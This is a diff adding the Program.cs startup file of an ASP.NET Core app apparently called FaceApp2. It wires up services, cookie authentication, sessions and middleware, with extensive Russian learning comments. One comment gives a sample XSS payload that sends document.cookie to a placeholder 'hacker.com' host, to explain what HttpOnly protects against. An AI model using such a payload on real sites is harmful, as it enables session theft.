@@ -1,0 +1,127 @@
+﻿
+//using Microsoft.AspNetCore.Mvc;
+
+using FaceApp2.services;
+using FaceApp2.wwwroot;
+using Microsoft.AspNetCore.Authentication;
+using Microsoft.AspNetCore.Authentication.Cookies;
+using Microsoft.AspNetCore.Authentication.JwtBearer;
+using Microsoft.Extensions.Configuration;
+using Microsoft.Extensions.Options;
+using Microsoft.IdentityModel.Tokens;
+using OfficeOpenXml.FormulaParsing.LexicalAnalysis;
+using System;
+using System.Net;
+
+namespace FaceApp2
+{
+    public class Program
+    {
+        public static void Main(string[] args)
+        {
+            var builder = WebApplication.CreateBuilder(args); 
+            // В ASP.NET Core работает Dependency Injection (DI), который автоматически передаёт зарегистрированные сервисы в конструкторы контроллеров (и других классов).
+
+            builder.Logging.AddConsole();
+
+            // Add services to the container.
+            builder.Services.AddControllersWithViews();
+
+            builder.Services.AddMemoryCache(); // Добавляем MemoryCache
+           
+            // Регистрируем конфигурацию DatabaseSettingsService
+            builder.Services.Configure<DatabaseSettingsService>(builder.Configuration.GetSection("ConnectionStrings")); // Секция из appsettings.json
+            builder.Services.AddScoped<SendCodeOnMale>(); // Регистрируем генерацию кода. ASP.NET Core автоматически внедрит IMemoryCache в конструктор SendCodeOnMale
+                                                          // Ведь IMemoryCache уже зарегистрирован в DI-контейнере по умолчанию. DI сделает это за тебя автоматически. 
+            builder.Services.AddScoped<MyDatabaseService>(); //Регистрируем MyDatabaseService(если он зависит от конфигурации)  Или Transient/Singleton, в зависимости от логики
+
+            builder.Services.AddScoped<GenerateJWTtokenService>();
+            // builder.Services.AddSingleton<GenerateJWTtokenService>(); если сервис не будет иметь состояния то быть синглтоном(Сервис не хранит данных между вызовами методов)
+            // Scoped создаёт один экземпляр на HTTP-запрос.
+            // Singleton создаёт один экземпляр на всё время работы приложения. состояние сохраняется между запросами. В моем случае подходят оба. 
+            // Transient – новый экземпляр каждый раз, когда сервис запрашивается. (даже в рамках одного HTTP-запроса).
+            // в рамках одного HTTP-запроса сервис с жизненным циклом Scoped можно вызывать много раз, но экземпляр останется тем же самым. Тип если там поле интовое, 
+            // и условный метод GetNext() который увеличивает значение на 1, то с AddScoped счетчик с каждым вызовом метода будет расти, а с Transient сбрасываться
+
+            // вот, и теперь Теперь MyDatabaseService и SendCodeOnMale доступны для внедрения
+            builder.Services.AddScoped<AccountService>(provider =>
+            {
+                var dbService = provider.GetRequiredService<MyDatabaseService>();
+                var sendCodeService = provider.GetRequiredService<SendCodeOnMale>();
+                var GenerateJWT = provider.GetRequiredService<GenerateJWTtokenService>();
+                return new AccountService(dbService.GetConnectionString(), sendCodeService, GenerateJWT);
+            }); // Регистрируем наш сервис по управлению аккаунтом(регистр, логин, удаление и.т.д.) (передаём строку подключения через MyDatabaseService)
+
+
+            //Configure — для настроек Привязывает секцию конфигурации(например, из appsettings.json) к классу-модели и регистрирует её как IOptions<T>.
+            // AddScoped - для сервисов Регистрирует класс в DI-контейнере с указанным временем жизни (Scoped, Transient, Singleton).
+
+            builder.Services.AddAuthorization();
+            builder.Services.AddAuthentication(CookieAuthenticationDefaults.AuthenticationScheme).AddCookie(options =>  // Аутентификационные куки — для проверки входа и ролей
+            {
+                options.LoginPath = "/Auth/Login"; // Сессионные и аутентификационные куки работают вместе, но отвечают за разные задачи. 
+                options.Cookie.HttpOnly = true;    // Данные аутент. куки в самой куке. проверяются первыми. Определяют, авторизован ли пользователь. Без них [Authorize] не будет работать.
+                options.Cookie.IsEssential = true; // В данные сессионной куки на сервере, Используются после аутентификации. Хранят дополнительные данные(дарк  тема, настройки UI).
+            }); 
+
+
+            // // Добавляем сервис сессий (хранилище в памяти по умолчанию)
+            builder.Services.AddSession(options =>  // Для реализации сессии в ASP.NET Core фреймворк предоставляет встроенные механизмы.
+            {
+                options.IdleTimeout = TimeSpan.FromMinutes(20); // Время жизни сессии
+                options.Cookie.HttpOnly = true; // Защита от XSS.  Если кука не видна HttpOnly работает. Если видна то где то в коде HttpOnly переопределяется.
+                // Браузер автоматически прикрепляет куки в хэдер, даже если HttpOnly=true. Это нормально и не означает уязвимость, а просто инфа.
+                // Чтоб проверить, доступна ли кука для JS надо ввести в консоль console.log(document.cookie) и если тут кука появилась(ОДИН В ОДИН) что и в Network, то это БЭД. 
+                // Ну а если чуть другая запись, то вроде норм(мб скрыта), а если ваще её нет, то норм. Короче если Кука .AspNetCore.Session в Application/Network, но не в document.cookie это норм. 
+                // Чтоб тип получил куку из Network ему нужно: Физдоступ к моему кому(открыть DevTools) или перехватить трафик(если сайт без HTTPS). А так для вредоный js его не прочитает
+                // fetch('https://hacker.com/steal?cookie=' + document.cookie); вот вредоносный код.
+                options.Cookie.IsEssential = true; // Обязательная кука
+            });
+
+            
+
+            var app = builder.Build();
+
+            // это пример Middleware. Это не кэш, а скорее "цепочка фильтров" для запросов. Middleware-глобально(все запросы). Атрибуты(Authorize)-конкретные контроллеры/методы
+            // Запрос → Middleware 1 → Middleware 2 → Контроллер → Middleware 2 → Middleware 1 → Ответ. 
+            app.UseAuthentication(); // Сначала аутентификация потом сессии(UseSession)  для порядка Middleware это критично!
+            app.UseAuthorization();   // Обязательно для [Authorize]. активирует проверку атрибутов [Authorize]
+            app.UseStaticFiles(); // Отдаёт статические файлы(CSS, JS, изображения) из папки wwwroot
+            app.UseSession();     // Включает поддержку сессий. Добавляет HttpContext.Session
+            // Ошибка: Если поставить UseSession() до UseStaticFiles(), сессии будут пытаться обрабатывать запросы к CSS/JS (это лишняя нагрузка).
+
+            app.MapControllerRoute( name: "default", pattern: "{controller=Video}/{action=DownloadVideo}"); // Это Endpoint Middleware, маршрутизирует запросы к контроллерам.
+            app.Run();
+
+            //Если клиентская часть — React(Vite или другой SPA - фреймворк) Легко интегрируется с мобильными приложениями, если они появятся в будущем. 
+            // Бэкенд (ASP.NET):  Генерирует JWT при логине. Проверяет токен в заголовке Authorization: Bearer<token>.
+            // Фронтенд(React):  Сохраняет JWT в httpOnly-куках(безопаснее) или localStorage(проще, но риск XSS). При каждом запросе добавляет токен в заголовок.
+
+            //Итоговые рекомендации Если проект полностью на React → JWT. Если проект на Razor Pages → Cookie. Если гибрид(React +Razor Pages) → JWT для API + Cookie для SSR.
+            //Совет: Для SPA лучше всё же использовать JWT в httpOnly - куках(а не в localStorage), чтобы избежать XSS.
+
+            // КАК ТЭСТИРОВАТЬ ТОКЕН В КОДЕ.
+            /* builder.Services.AddAuthentication(JwtBearerDefaults.AuthenticationScheme)
+            .AddJwtBearer(options =>
+             {
+             options.TokenValidationParameters = new TokenValidationParameters
+             {
+             ValidateAudience = true,
+             ValidAudience = builder.Configuration["Jwt:Audience"],
+             ValidateIssuer = true,
+             ValidIssuer = builder.Configuration["Jwt:Issuer"],
+             // ... остальные параметры
+              };
+             });*/
+
+
+
+            
+
+
+
+        }
+
+
+    }
+}
